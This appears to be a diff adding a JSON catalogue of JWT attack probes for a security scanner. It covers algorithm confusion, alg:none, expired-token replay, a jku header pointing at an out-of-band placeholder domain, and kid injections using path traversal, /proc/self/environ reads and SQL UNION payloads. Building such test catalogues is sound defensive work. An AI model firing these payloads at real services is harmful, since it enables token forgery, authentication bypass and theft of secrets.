@@ -1,0 +1,234 @@
+{
+  "category": "jwt",
+  "entries": [
+    {
+      "category": "jwt",
+      "confidence": "firm",
+      "cwe": 347,
+      "id": "jwt-algorithm-confusion",
+      "indicators": [
+        "200 with forged claims"
+      ],
+      "kind": "header",
+      "mode": "probe",
+      "owasp": "API2:2023",
+      "payload": "alg:HS256 signed with the RS256 public key",
+      "provenance": [
+        {
+          "ref": "PortSwigger - JWT algorithm confusion; requires public key (often at /jwks.json or /.well-known/jwks.json)",
+          "source": "curated"
+        }
+      ],
+      "severity": "critical",
+      "tags": [
+        "algorithm-confusion",
+        "jwt",
+        "rs256-hs256"
+      ],
+      "technique": "algorithm-confusion"
+    },
+    {
+      "category": "jwt",
+      "confidence": "firm",
+      "cwe": 613,
+      "id": "jwt-expiry-not-enforced",
+      "indicators": [
+        "200 after exp passed"
+      ],
+      "kind": "header",
+      "mode": "probe",
+      "owasp": "API2:2023",
+      "payload": "expired token replayed",
+      "provenance": [
+        {
+          "ref": "OWASP WSTG-SESS - token expiry",
+          "source": "curated"
+        }
+      ],
+      "severity": "medium",
+      "tags": [
+        "expiry",
+        "jwt"
+      ],
+      "technique": "expiry-not-enforced"
+    },
+    {
+      "category": "jwt",
+      "confidence": "tentative",
+      "cwe": 347,
+      "id": "jwt-jku-header-injection",
+      "indicators": [
+        "server fetches attacker JWKS"
+      ],
+      "kind": "header",
+      "mode": "probe",
+      "owasp": "API2:2023",
+      "payload": "jku: https://{{OOB_DOMAIN}}/jwks.json",
+      "provenance": [
+        {
+          "ref": "PortSwigger - JWKS spoofing via jku header",
+          "source": "curated"
+        }
+      ],
+      "severity": "high",
+      "tags": [
+        "jku",
+        "jwt"
+      ],
+      "technique": "jku-header-injection"
+    },
+    {
+      "category": "jwt",
+      "confidence": "tentative",
+      "cwe": 347,
+      "id": "jwt-kid-injection",
+      "indicators": [],
+      "kind": "header",
+      "mode": "probe",
+      "owasp": "API2:2023",
+      "payload": "../../dev/null",
+      "provenance": [
+        {
+          "file": "scripts/agent.py",
+          "license": "Apache-2.0",
+          "name": "testing-for-json-web-token-vulnerabilities",
+          "skill_version": "1.0",
+          "source": "skill",
+          "symbol": "payloads"
+        }
+      ],
+      "severity": "high",
+      "tags": [],
+      "technique": "kid-injection"
+    },
+    {
+      "category": "jwt",
+      "confidence": "tentative",
+      "cwe": 347,
+      "id": "jwt-kid-injection-2",
+      "indicators": [],
+      "kind": "header",
+      "mode": "probe",
+      "owasp": "API2:2023",
+      "payload": "' UNION SELECT 'secret' --",
+      "provenance": [
+        {
+          "file": "scripts/agent.py",
+          "license": "Apache-2.0",
+          "name": "testing-for-json-web-token-vulnerabilities",
+          "skill_version": "1.0",
+          "source": "skill",
+          "symbol": "payloads"
+        }
+      ],
+      "severity": "high",
+      "tags": [],
+      "technique": "kid-injection"
+    },
+    {
+      "category": "jwt",
+      "confidence": "tentative",
+      "cwe": 347,
+      "id": "jwt-kid-injection-3",
+      "indicators": [],
+      "kind": "header",
+      "mode": "probe",
+      "owasp": "API2:2023",
+      "payload": "/proc/self/environ",
+      "provenance": [
+        {
+          "file": "scripts/agent.py",
+          "license": "Apache-2.0",
+          "name": "testing-for-json-web-token-vulnerabilities",
+          "skill_version": "1.0",
+          "source": "skill",
+          "symbol": "payloads"
+        }
+      ],
+      "severity": "high",
+      "tags": [],
+      "technique": "kid-injection"
+    },
+    {
+      "category": "jwt",
+      "confidence": "tentative",
+      "cwe": 22,
+      "id": "jwt-kid-path-traversal",
+      "indicators": [
+        "signature verifies against empty/null key"
+      ],
+      "kind": "header",
+      "mode": "probe",
+      "owasp": "API2:2023",
+      "payload": "kid: ../../../../dev/null",
+      "provenance": [
+        {
+          "ref": "PortSwigger - JWT header parameter injection (kid)",
+          "source": "curated"
+        }
+      ],
+      "severity": "high",
+      "tags": [
+        "jwt",
+        "kid"
+      ],
+      "technique": "kid-path-traversal"
+    },
+    {
+      "category": "jwt",
+      "confidence": "tentative",
+      "cwe": 89,
+      "id": "jwt-kid-sql-injection",
+      "indicators": [
+        "signature verifies against injected value"
+      ],
+      "kind": "header",
+      "mode": "aggressive",
+      "owasp": "API2:2023",
+      "payload": "kid: aaa' UNION SELECT 'secret",
+      "provenance": [
+        {
+          "ref": "HackTricks - JWT kid SQL injection",
+          "source": "curated"
+        }
+      ],
+      "severity": "high",
+      "tags": [
+        "jwt",
+        "kid",
+        "sqli"
+      ],
+      "technique": "kid-sql-injection"
+    },
+    {
+      "category": "jwt",
+      "confidence": "firm",
+      "cwe": 347,
+      "id": "jwt-none-algorithm",
+      "indicators": [
+        "200 with forged claims"
+      ],
+      "kind": "header",
+      "mode": "probe",
+      "owasp": "API2:2023",
+      "payload": "alg:none",
+      "provenance": [
+        {
+          "ref": "PortSwigger - JWT attacks: Accepting arbitrary signatures (alg=none). Variants: none/None/NONE/nOnE, empty + non-empty signature",
+          "source": "curated"
+        }
+      ],
+      "severity": "critical",
+      "tags": [
+        "alg-none",
+        "jwt"
+      ],
+      "technique": "none-algorithm"
+    }
+  ],
+  "generators": [
+    "extract_skills@54a79883",
+    "extract_vault@621072a"
+  ],
+  "schema_version": 1
+}
